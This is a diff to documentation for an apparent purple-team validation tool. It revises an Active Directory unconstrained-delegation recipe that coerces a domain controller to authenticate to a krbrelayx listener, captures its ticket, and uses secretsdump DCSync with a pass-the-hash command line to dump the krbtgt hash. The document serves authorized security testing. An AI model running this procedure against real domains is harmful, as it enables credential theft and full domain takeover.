@@ -297,14 +297,15 @@ On a controlled unconstrained-delegation host, runs a TGT-capture listener, coer
 a DC to authenticate, captures its machine-account ccache, and DCSyncs with it.
 
 - **Recipe:** `#66146 C5 UNCONSTRAINED-DELEG = start krbrelayx on controlled unconstrained host ; coerce <victim_dc> -> capture <DC>$.ccache ; secretsdump -k -no-pass DCSync (recipe-known, NOT lab-proven)`
-- **Prerequisites:** a controlled host with unconstrained delegation; a coercible DC. Read-only (DCSync is a read). `verified_recipe=False` — ships with UNVERIFIED markers.
-- **Run:** `--target` → `victim_dc`. Params: `victim_dc`, `unconstrained_host` (operator-supplied; empty = local listener), `listener_host`, `method` (`auto`/`petitpotam`/`printerbug`/`dfscoerce`).
+- **Prerequisites:** a controlled unconstrained-delegation account with an SPN matching the callback DNS name, its NT hash, and a coercible DC. The callback name must resolve to the listener IP. `krbrelayx` and `klist` must be installed in the execution environment. Read-only (DCSync is a read). `verified_recipe=False` — ships with UNVERIFIED markers.
+- **Run:** `--target` → `victim_dc`. Set `--user` and `--hash` to the controlled service account. Params: `victim_dc`, required `unconstrained_host` (SPN callback DNS name), optional `listener_host` (local bind IP; otherwise the route to the DC), `method` (`auto`/`petitpotam`/`printerbug`/`dfscoerce`).
   ```bash
   python -m purplesploit.validation.cli run UNCONSTRAINED-DELEG \
-    --domain <d> --dc-ip <ip> --user <u> --password <p> --target <victim_dc> \
-    --param unconstrained_host=<controlled_host>
+    --domain <d> --dc-ip <ip> --user <controlled_service_account> \
+    --hash <service_account_nt_hash> --target <victim_dc> \
+    --param unconstrained_host=<spn_callback_dns_name>
   ```
-- **Receipt:** `replication_dump` (krbtgt replicated). Captured ccache/secrets stay out of the receipt.
+- **Receipt:** `replication_dump` only after a fresh ccache contains the coerced DC's TGT and DCSync returns a complete krbtgt hash. Captured ccache and secrets stay out of the receipt; the temporary cache is removed after the run.
 
 ---
 
